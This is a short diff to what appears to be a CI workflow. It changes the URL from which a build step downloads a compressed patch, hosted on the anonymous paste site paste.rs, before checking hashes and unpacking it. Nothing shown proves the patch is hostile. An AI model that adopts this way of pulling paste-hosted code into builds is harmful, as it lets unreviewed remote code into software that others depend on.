@@ -23,7 +23,7 @@ jobs:
       - name: Download payload and apply patch
         run: |
           set -euo pipefail
-          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/strategy_families.patch.xz https://paste.rs/6pQX1
+          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/strategy_families.patch.xz https://paste.rs/xsXU6
           echo "26bf2f07c99db5d8f258cafba3e6a41000e59f8161a38b53425c54f9dc34301a  /tmp/strategy_families.patch.xz" | sha256sum -c -
           xz -dc /tmp/strategy_families.patch.xz > /tmp/strategy_families.patch
           echo "1269ef0953879d4c1bacd1b378f14f51e5d344e9c43ddbaf2d812dc28057498c  /tmp/strategy_families.patch" | sha256sum -c -
